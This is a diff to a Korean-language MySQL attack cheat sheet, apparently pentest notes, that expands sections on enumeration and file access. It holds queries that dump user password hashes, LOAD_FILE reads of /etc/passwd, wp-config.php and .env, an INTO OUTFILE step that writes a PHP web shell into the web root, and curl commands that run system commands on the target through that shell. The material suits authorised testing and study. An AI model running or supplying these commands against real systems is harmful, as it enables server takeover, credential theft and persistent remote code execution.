@@ -61,42 +61,52 @@ mysql -h <IP> -u root --connect-timeout=5 -e "SELECT 1;" 2>/dev/null
 ```
 
 ---
-
 ## 3. 기본 명령어
 
 ```sql
+-- <...> 부분은 조회하려는 DB, 테이블, 계정의 실제 이름으로 바꿔 실행
+
 -- 데이터베이스 목록
 SHOW DATABASES;
 
--- 데이터베이스 선택
-USE database_name;
+-- 현재 선택한 데이터베이스 확인 및 다른 데이터베이스 선택
+SELECT DATABASE();
+USE <DB명>;
 
--- 테이블 목록
+-- 현재 데이터베이스의 테이블 목록
 SHOW TABLES;
+-- 데이터베이스를 바꾸지 않고 특정 데이터베이스의 테이블 목록 확인
+SHOW TABLES FROM <DB명>;
 
--- 테이블 구조
-DESCRIBE table_name;
-SHOW COLUMNS FROM table_name;
+-- 테이블의 컬럼 이름, 자료형, NULL 허용 여부 등 확인
+DESCRIBE <테이블명>;
+SHOW COLUMNS FROM <테이블명>;
 
 -- 데이터 조회
-SELECT * FROM users;
-SELECT user, password FROM mysql.user;    -- MySQL 사용자 해시
-SELECT user, authentication_string FROM mysql.user;    -- MySQL 5.7+
+-- 현재 데이터베이스의 지정한 테이블에서 모든 컬럼 조회
+SELECT * FROM <테이블명>;
+-- 결과가 많을 때 조회할 행 수 제한
+SELECT * FROM <테이블명> LIMIT <행_수>;
+-- 필요한 컬럼만 조회
+SELECT <컬럼명> FROM <테이블명>;
+SELECT user, password FROM mysql.user;    -- 구버전의 MySQL 사용자 해시 컬럼
+SELECT user, authentication_string FROM mysql.user;    -- MySQL 5.7+ 사용자 인증 정보 컬럼
 
--- 현재 사용자
+-- USER(): 접속할 때 사용한 계정, CURRENT_USER(): 권한 검사에 사용되는 계정
 SELECT user();
 SELECT current_user();
 
--- MySQL 버전
+-- MySQL/MariaDB 버전 확인
 SELECT version();
 
--- 데이터 디렉터리
+-- 데이터 저장 디렉터리와 파일 읽기/쓰기 제한 경로 확인
 SHOW VARIABLES LIKE 'datadir';
 SHOW VARIABLES LIKE 'secure_file_priv';    -- 파일 읽기/쓰기 허용 경로
 
--- 권한 확인
+-- 현재 계정에 부여된 권한 확인
 SHOW GRANTS;
-SHOW GRANTS FOR 'user'@'localhost';
+-- 특정 계정의 권한 확인: 계정명과 호스트명을 각각 바꿔 입력
+SHOW GRANTS FOR '<계정명>'@'<호스트명>';
 ```
 
 ---
@@ -104,6 +114,9 @@ SHOW GRANTS FOR 'user'@'localhost';
 ## 4. 파일 읽기 (FILE 권한 필요)
 
 ```sql
+-- MySQL 서버 컴퓨터에 있는 파일을 읽음: <절대_파일_경로>를 실제 경로로 교체
+SELECT LOAD_FILE('<절대_파일_경로>');
+
 -- /etc/passwd 읽기
 SELECT LOAD_FILE('/etc/passwd');
 
@@ -111,30 +124,69 @@ SELECT LOAD_FILE('/etc/passwd');
 SELECT LOAD_FILE('/var/www/html/wp-config.php');
 SELECT LOAD_FILE('/var/www/html/.env');
 
--- NULL이 반환되면 권한 없거나 파일 없음
+-- Windows 서버의 일반적인 시스템 파일 읽기 예시
+SELECT LOAD_FILE('C:/Windows/win.ini');
+
+-- NULL이 반환되면 파일 부재, FILE 권한 부족, 서버 프로세스의 읽기 권한 부족 등을 확인
 -- secure_file_priv 확인
 SHOW VARIABLES LIKE 'secure_file_priv';
 ```
-
 ---
-
 ## 5. 파일 쓰기 (INTO OUTFILE)
 
+### 웹 셸 파일 작성
+
 ```sql
--- 웹쉘 작성 (웹 루트 쓰기 가능 + secure_file_priv 비활성화 시)
+-- MySQL 서버와 웹 서버가 공유하는 웹 문서 루트에 작성
+-- <웹_문서_루트>를 확인한 실제 경로로 교체
+-- Linux 경로 예시: /var/www/html/shell.php
+-- Windows 경로 예시: C:/inetpub/wwwroot/shell.php (PHP 실행이 설정된 경우)
+-- FILE 권한, 서버 프로세스의 쓰기 권한, secure_file_priv 제한을 확인
+SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE '<웹_문서_루트>/shell.php';
+
+-- 기존 Linux 웹 루트 예시
 SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE '/var/www/html/shell.php';
 
--- 다른 경로 시도
+-- 웹 문서 루트가 아래 경로로 확인된 경우의 다른 예시
 SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE '/var/www/shell.php';
 SELECT "<?php system($_GET['cmd']); ?>" INTO OUTFILE '/srv/http/shell.php';
 
--- 권한 확인
+-- INTO OUTFILE은 이미 존재하는 파일을 덮어쓰지 않음
+-- secure_file_priv 확인
 SHOW VARIABLES LIKE 'secure_file_priv';
--- 비어있으면 = 제한 없음 (쓰기 가능)
--- NULL = 쓰기 불가
+-- 비어있으면 = 경로 제한 없음
+-- NULL = 파일 쓰기 불가
 -- 경로 = 해당 경로에서만 가능
 ```
 
+### 웹 셸로 명령 실행
+
+```bash
+# 칼리에서 실행. <대상_IP>를 웹 서버 주소로 교체
+# 웹 서버의 포트나 shell.php의 URL 경로가 다르면 URL도 수정
+
+# 웹 셸이 실행되는 계정 확인
+curl 'http://<대상_IP>/shell.php?cmd=whoami'
+
+# 실행할 명령어를 URL 인코딩해서 전달
+# 공백이나 역슬래시가 포함된 명령어에는 이 형식을 사용
+curl -G --data-urlencode 'cmd=<실행할_명령어>' 'http://<대상_IP>/shell.php'
+
+# Linux: 계정과 현재 디렉터리 확인
+curl -G --data-urlencode 'cmd=id' 'http://<대상_IP>/shell.php'
+curl -G --data-urlencode 'cmd=pwd' 'http://<대상_IP>/shell.php'
+
+# Linux: 디렉터리 목록과 파일 내용 확인
+curl -G --data-urlencode 'cmd=ls -la <디렉터리_경로>' 'http://<대상_IP>/shell.php'
+curl -G --data-urlencode 'cmd=cat <파일_절대경로>' 'http://<대상_IP>/shell.php'
+
+# Windows: 계정과 사용자 디렉터리 목록 확인
+curl -G --data-urlencode 'cmd=whoami' 'http://<대상_IP>/shell.php'
+curl -G --data-urlencode 'cmd=dir C:\Users' 'http://<대상_IP>/shell.php'
+
+# Windows: 지정한 파일 내용 확인
+curl -G --data-urlencode 'cmd=type C:\<디렉터리_경로>\<파일명>' 'http://<대상_IP>/shell.php'
+```
 ---
 
 ## 6. UDF (User Defined Function) — 명령 실행
